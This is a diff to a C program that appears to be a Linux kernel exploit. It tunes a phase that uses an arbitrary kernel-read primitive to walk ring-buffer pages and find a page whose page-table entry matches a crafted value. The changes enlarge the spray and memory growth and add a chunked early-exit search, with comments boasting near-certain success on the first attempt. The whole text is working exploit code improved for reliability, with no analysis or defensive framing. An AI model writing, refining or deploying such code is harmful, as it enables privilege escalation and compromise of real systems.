@@ -922,7 +922,7 @@ int main(int argc, char **argv) {
     if (argc > 3) g_rcpu = atoi(argv[3]);
     if (argc > 4) g_pa_base = strtoull(argv[4], NULL, 0);
     if (argc > 5) spray_b = atoi(argv[5]);
-    int grow_kb = 504;
+    int grow_kb = 1020;   /* 256 pages: ~99%+ attempt0 with chunked early-exit walk */
     if (argc > 6) grow_kb = atoi(argv[6]);
     { const char *tc = getenv("TCPU"); if (tc) g_tcpu = atoi(tc); }
     g_pid = (int)syscall(SYS_gettid);
@@ -1058,7 +1058,7 @@ int main(int argc, char **argv) {
     uint64_t pte_zero = (g_pa_base + OFF_PA_Z) | PTE_ZERO_FLAGS;
     logmsg("pte_zero=0x%llx", (unsigned long long)pte_zero);
     uint64_t nr_pages = 0;
-    enum { MAXP = 128 };
+    enum { MAXP = 256 };
     int np = 0;
     uint64_t bp[MAXP], pg[MAXP];
     int good[MAXP];
@@ -1103,52 +1103,73 @@ int main(int argc, char **argv) {
         logmsg("nr_pages~%llu (grow_kb=%d attempt=%d)", (unsigned long long)nr_pages, grow_kb, attempt);
         check(nr_pages >= 3, "nr_pages_ge3");
         np = (int)(nr_pages > MAXP ? MAXP : nr_pages);
-        memset(bp, 0, sizeof(bp)); memset(pg, 0, sizeof(pg));
+        memset(bp, 0, sizeof(bp)); memset(pg, 0, sizeof(pg)); memset(good, 0, sizeof(good));
         read_u64(cpu_buf + 0x38, &bp[0]);
-        for (int i = 1; i < np; i++) {
-            uint64_t nx = 0;
-            if (bp[i-1] && (bp[i-1] >> 48) == 0xffff) { read_u64(bp[i-1] + 0x00, &nx); bp[i] = nx & ~3ULL; }
-        }
-        tmark("p3_bpwalk");
         {
-            for (int b0 = 0; b0 < np; b0 += 32) {
-                int cnt = np - b0 > 32 ? 32 : np - b0;
-                uint64_t ra[32]; uint64_t rv[32];
-                for (int i = 0; i < cnt; i++) { ra[i] = bp[b0 + i] + 0x38; rv[i] = 0; }
-                kb_read_u64s(ra, rv, cnt);
-                for (int i = 0; i < cnt; i++) pg[b0 + i] = rv[i];
-            }
-        }
-        tmark("p3_pg");
-        memset(good, 0, sizeof(good));
-        {
+            /* Walk the bpage list in chunks of CH and sig-check each chunk as
+             * soon as it is walked; stop at the first chunk containing a good
+             * page.  Good pages are spread uniformly over the ring, so this
+             * cuts the average number of sequential 99163 reads (the dominant
+             * cost) by ~2-3x while keeping the same hit probability. */
+            enum { CH = 16 };
             uint8_t hi_exp = (uint8_t)((pte_zero >> 56) & 0xff);
-            /* 2 slots per page: 6 low bytes of PTE[0] (pte_zero) + top byte at +7 */
             uint32_t lo6 = (uint32_t)(pte_zero & 0xffffffffULL);
-            for (int b0 = 0; b0 < np; b0 += 8) {
-                int cnt = np - b0 > 8 ? 8 : np - b0;
-                uint64_t ra[16]; uint8_t out[16][16]; int olen[16]; int nreq = 0; int ci[16];
-                for (int k = 0; k < cnt; k++) {
-                    int i = b0 + k;
-                    if (!bp[i] || (bp[i] >> 48) != 0xffff || pg[i] < 0xffffff8000000000ULL || pg[i] >= 0xffffffc000000000ULL) continue;
-                    uint64_t nb = pg[i] + 4096;
-                    ci[nreq] = i; ra[nreq++] = nb;
-                    ci[nreq] = i; ra[nreq++] = nb + 7;
+            int nwalked = 0;
+            for (int c0 = 0; c0 < np && target < 0; c0 += CH) {
+                int c1 = c0 + CH > np ? np : c0 + CH;
+                for (int i = c0; i < c1; i++) {
+                    if (i == 0) continue;
+                    uint64_t nx = 0;
+                    if (bp[i-1] && (bp[i-1] >> 48) == 0xffff) { read_u64(bp[i-1] + 0x00, &nx); bp[i] = nx & ~3ULL; }
                 }
-                if (nreq == 0) continue;
-                int rc = kb_read_raw_adapt(ra, nreq, out, olen);
-                if (rc != 0) { logmsg("sig batch failed rc=%d", rc); continue; }
-                for (int k = 0; k + 1 < nreq; k += 2) {
-                    int i = ci[k];
-                    int q0ok = (olen[k] == 4 && memcmp(out[k], &lo6, 4) == 0 &&
-                                olen[k+1] >= 1 && out[k+1][0] == hi_exp);
-                    good[i] = q0ok;
+                if (c0 == 0) tmark("p3_bpwalk");
+                {
+                    int cnt = c1 - c0;
+                    uint64_t ra[32]; uint64_t rv[32];
+                    for (int i = 0; i < cnt; i++) { ra[i] = bp[c0 + i] + 0x38; rv[i] = 0; }
+                    kb_read_u64s(ra, rv, cnt);
+                    for (int i = 0; i < cnt; i++) pg[c0 + i] = rv[i];
                 }
+                if (c0 == 0) tmark("p3_pg");
+                /* 1 slot per page (16 pages per batch): low 4 bytes of PTE[0]
+                 * must equal pte_zero's low 4 bytes with string length 4 (the
+                 * NUL at byte 4); confirm the top byte at +7 only for the
+                 * matching candidates (1 extra batch, usually empty). */
+                {
+                    uint64_t ra[16]; uint8_t out[16][16]; int olen[16]; int nreq = 0; int ci[16];
+                    for (int i = c0; i < c1 && nreq < 16; i++) {
+                        if (!bp[i] || (bp[i] >> 48) != 0xffff || pg[i] < 0xffffff8000000000ULL || pg[i] >= 0xffffffc000000000ULL) continue;
+                        ci[nreq] = i; ra[nreq++] = pg[i] + 4096;
+                    }
+                    if (nreq > 0) {
+                        int rc = kb_read_raw_adapt(ra, nreq, out, olen);
+                        if (rc != 0) { logmsg("sig batch failed rc=%d", rc); }
+                        else {
+                            int cand[16], nc = 0;
+                            for (int k = 0; k < nreq; k++) {
+                                if (olen[k] == 4 && memcmp(out[k], &lo6, 4) == 0) cand[nc++] = k;
+                            }
+                            if (nc > 0) {
+                                uint64_t ra2[16]; uint8_t out2[16][16]; int olen2[16];
+                                for (int k = 0; k < nc; k++) ra2[k] = ra[cand[k]] + 7;
+                                int rc2 = kb_read_raw_adapt(ra2, nc, out2, olen2);
+                                if (rc2 == 0) {
+                                    for (int k = 0; k < nc; k++)
+                                        good[ci[cand[k]]] = (olen2[k] >= 1 && out2[k][0] == hi_exp);
+                                } else {
+                                    logmsg("sig confirm batch failed rc=%d", rc2);
+                                }
+                            }
+                        }
+                    }
+                }
+                if (c0 == 0) tmark("p3_sig");
+                nwalked = c1;
+                for (int i = c1 - 1; i >= c0; i--) if (good[i]) { target = i; break; }
+                if (target >= 0) break;
             }
+            for (int i = 0; i < nwalked; i++) logmsg("ring[%d] pg=0x%llx good=%d", i, (unsigned long long)pg[i], good[i]);
         }
-        tmark("p3_sig");
-        for (int i = 0; i < np; i++) logmsg("ring[%d] pg=0x%llx good=%d", i, (unsigned long long)pg[i], good[i]);
-        for (int i = np - 1; i >= 0; i--) if (good[i]) { target = i; break; }
         logmsg("VERIFY attempt=%d target_idx=%d (np=%d)", attempt, target, np);
     }
     tmark("phase3_done");
